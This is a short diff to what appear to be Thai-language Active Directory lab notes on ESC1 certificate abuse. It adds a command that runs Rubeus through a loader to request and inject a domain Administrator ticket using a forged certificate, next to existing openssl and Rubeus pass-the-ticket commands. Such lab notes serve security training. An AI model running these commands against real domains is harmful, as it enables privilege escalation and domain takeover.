@@ -65,6 +65,10 @@ openssl pkcs12 -in C:\AD\Tools\esc1.pem -keyex -CSP "Microsoft Enhanced Cryptogr
 Rubeus.exe asktgt /user:administrator /certificate:esc1.pfx /password:SecretPass@123 /ptt
 ```
 
+```powershell
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:moneycorp.local\Administrator /dc:mcorp-dc.moneycorp.local /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
+```
+
 → ได้ TGT ของ Administrator เลยครับ
 
 ---
